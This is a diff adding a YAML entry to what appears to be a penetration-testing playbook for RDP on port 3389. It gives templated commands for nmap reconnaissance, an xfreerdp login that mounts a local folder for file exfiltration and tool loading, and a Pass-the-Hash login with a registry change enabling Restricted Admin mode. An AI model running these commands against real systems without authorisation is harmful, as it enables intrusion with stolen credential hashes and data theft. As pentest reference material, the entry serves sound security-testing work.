@@ -1,0 +1,50 @@
+id: rdp
+title: Remote Desktop Protocol (RDP - Port 3389)
+category: network
+description: Methodology for RDP on port 3389. Covers security settings checks (rdp-sec-check), xfreerdp high-fidelity connections with local drive mounts, and Pass-the-Hash over RDP (Restricted Admin).
+triggers:
+  ports:
+    - 3389
+tags:
+  - rdp
+  - remote-desktop
+  - windows
+  - gui
+techniques:
+  - id: rdp-sec-check
+    title: RDP Security Standards & NLA Audit
+    phase: reconnaissance
+    purpose: Inspect supported encryption protocols (Standard RDP, SSL/TLS, CredSSP/NLA) and check for BlueKeep vulnerability.
+    commands:
+      - cmd: nmap -p 3389 --script rdp-enum-encryption,rdp-ntlm-info -sV {{TARGET}}
+    expectedOutput:
+      - '| rdp-enum-encryption: Native RDP: SUCCESS, SSL: SUCCESS'
+      - '| rdp-ntlm-info: Target_Name: CORP, NetBIOS_Domain_Name: CORP'
+    commonMistakes:
+      - If NLA (Network Level Authentication) is disabled, target might be vulnerable to older RDP exploits.
+    references:
+      - https://book.hacktricks.xyz/network-services-pentesting/pentesting-rdp
+  - id: rdp-xfreerdp-connect
+    title: Interactive RDP Login with Mounted Local Drive (xfreerdp)
+    phase: exploitation
+    purpose: Connect to the remote Windows desktop with dynamic resolution, clipboard sharing, and a mounted local folder for instant file exfiltration/tool loading.
+    commands:
+      - cmd: xfreerdp /u:'{{USERNAME}}' /p:'{{PASSWORD}}' /d:{{DOMAIN|corp.local}} /v:{{TARGET}} /dynamic-resolution +clipboard /drive:share,/tmp
+    expectedOutput:
+      - '[Connected to Windows Graphical Desktop - Mounted drive accessible via \\tsclient\share]'
+    commonMistakes:
+      - Inside the Windows RDP session, access your mounted Kali `/tmp` folder at `\\tsclient\share` in File Explorer.
+    references:
+      - https://book.hacktricks.xyz/network-services-pentesting/pentesting-rdp
+  - id: rdp-pth-restricted-admin
+    title: Pass-the-Hash RDP Login (Restricted Admin Mode)
+    phase: exploitation
+    purpose: Log into RDP using an extracted NTLM password hash without cracking the cleartext password.
+    commands:
+      - cmd: xfreerdp /u:'{{USERNAME|Administrator}}' /pth:'{{HASH}}' /v:{{TARGET}} /restrictedAdmin
+    expectedOutput:
+      - '[Connected to Administrator Desktop via Restricted Admin Mode]'
+    commonMistakes:
+      - Requires `DisableRestrictedAdmin` registry key set to `0` (or enabled via `reg add HKLM\System\CurrentControlSet\Control\Lsa /v DisableRestrictedAdmin /t REG_DWORD /d 0 /f`).
+    references:
+      - https://book.hacktricks.xyz/network-services-pentesting/pentesting-rdp
